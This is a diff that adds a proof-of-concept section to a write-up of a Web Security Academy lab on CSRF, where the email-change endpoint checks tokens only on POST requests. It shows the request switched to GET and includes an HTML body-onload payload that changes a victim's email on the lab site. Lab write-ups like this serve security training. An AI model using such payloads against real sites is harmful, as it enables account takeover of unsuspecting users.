@@ -12,6 +12,52 @@ The email update endpoint validates CSRF tokens only when the request method is 
 6. Deliver the exploit to the victim.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+Generated link: https://0af7002903ddc72c818c574600ce0059.web-security-academy.net/
+
+
+
+
+![img](images/Lab_12_CSRF_Method_Validation/1.png)
+
+
+
+![img](images/Lab_12_CSRF_Method_Validation/2.png)
+
+It is a POST request:
+
+
+
+![img](images/Lab_12_CSRF_Method_Validation/3.png)
+
+Change the method to GET:
+
+/my-account/change-email?email=test3%40test.com
+
+
+
+
+![img](images/Lab_12_CSRF_Method_Validation/4.png)
+
+You get a redirection code, if you follow it the email is updated:
+
+
+
+![img](images/Lab_12_CSRF_Method_Validation/5.png)
+
+
+
+![img](images/Lab_12_CSRF_Method_Validation/6.png)
+
+
+Payload:
+
+```
+<body onload="window.open('https://0af7002903ddc72c818c574600ce0059.web-security-academy.net/my-account/change-email?email=test3%40test.com')">
+```
+
+
+
+![img](images/Lab_12_CSRF_Method_Validation/7.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
